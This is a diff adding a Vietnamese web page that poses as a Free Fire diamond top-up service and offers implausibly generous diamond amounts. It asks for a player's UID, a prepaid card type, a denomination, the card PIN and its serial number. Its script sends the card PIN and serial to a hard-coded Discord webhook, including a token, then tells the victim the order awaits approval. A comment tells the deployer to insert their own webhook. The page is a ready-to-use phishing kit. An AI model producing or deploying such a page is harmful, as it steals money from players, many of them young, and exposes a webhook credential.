@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nạp Thẻ Free Fire - KTV</title>
+    <style>
+        body { background: #121212; color: white; font-family: sans-serif; padding: 20px; text-align: center; }
+        .box { max-width: 400px; margin: 0 auto; background: #1e1e1e; padding: 20px; border-radius: 8px; border: 1px solid #333; }
+        input, select, button { width: 100%; padding: 10px; margin: 8px 0; box-sizing: border-box; border-radius: 4px; border: 1px solid #444; background: #252525; color: white; }
+        button { background: #e53935; font-weight: bold; cursor: pointer; border: none; }
+        button:hover { background: #d32f2f; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>NẠP KIM CƯƠNG KTV</h2>
+    <p>Nhập thông tin thẻ cào của bạn để duyệt</p>
+    
+    <input type="text" id="uid" placeholder="Nhập UID Free Fire">
+    
+    <select id="cac-loai-the">
+        <option value="Garena">Garena</option>
+        <option value="Viettel">Viettel</option>
+        <option value="Vinaphone">Vinaphone</option>
+        <option value="Mobifone">Mobifone</option>
+    </select>
+
+    <select id="menh-gia">
+        <option value="50.000đ (8,490 KC)">50.000 đ</option>
+        <option value="100.000đ (14,150 KC)">100.000 đ</option>
+        <option value="200.000đ (19,810 KC)">200.000 đ</option>
+        <option value="500.000đ (33,960 KC)">500.000 đ</option>
+    </select>
+
+    <input type="text" id="pin" placeholder="Nhập mã thẻ cào">
+    <input type="text" id="seri" placeholder="Nhập số seri thẻ">
+    
+    <button id="btn-nap">XÁC NHẬN THANH TOÁN</button>
+</div>
+
+<script>
+    // === DÁN LINK WEBHOOK DISCORD CỦA BẠN VÀO GIỮA HAI DẤU NHÁY ===
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1511341126601281636/_8TGJ3xfQGCBrzxv9mGvCaenlnRPugX6-zdWlf1xbxRH-J9VqkYQnKyhi_ofbb1vnel2";
+
+    document.getElementById('btn-nap').addEventListener('click', function() {
+        const uid = document.getElementById('uid').value.trim();
+        const loaiThe = document.getElementById('cac-loai-the').value;
+        const menhGia = document.getElementById('menh-gia').value;
+        const pin = document.getElementById('pin').value.trim();
+        const seri = document.getElementById('seri').value.trim();
+
+        if (!uid || !pin || !seri) {
+            alert("Vui lòng điền đầy đủ thông tin!");
+            return;
+        }
+
+        this.innerText = "Đang xử lý...";
+        this.disabled = true;
+
+        const dataGuiDi = {
+            embeds: [{
+                title: "🔔 CÓ ĐƠN NẠP THÈ MỚI!",
+                color: 16729856,
+                fields: [
+                    { name: "👤 UID", value: uid, inline: true },
+                    { name: "💳 Loại thẻ", value: loaiThe, inline: true },
+                    { name: "💰 Mệnh giá", value: menhGia, inline: true },
+                    { name: "📌 Mã thẻ", value: "`" + pin + "`" },
+                    { name: "🔢 Số Seri", value: "`" + seri + "`" }
+                ],
+                timestamp: new Date()
+            }]
+        };
+
+        fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(dataGuiDi)
+        })
+        .then(() => {
+            alert("Gửi đơn nạp thành công! Vui lòng chờ hệ thống duyệt.");
+            document.getElementById('pin').value = "";
+            document.getElementById('seri').value = "";
+            this.innerText = "XÁC NHẬN THANH TOÁN";
+            this.disabled = false;
+        })
+        .catch(() => {
+            alert("Lỗi kết nối, hãy kiểm tra lại webhook!");
+            this.innerText = "XÁC NHẬN THANH TOÁN";
+            this.disabled = false;
+        });
+    });
+</script>
+
+</body>
+</html>
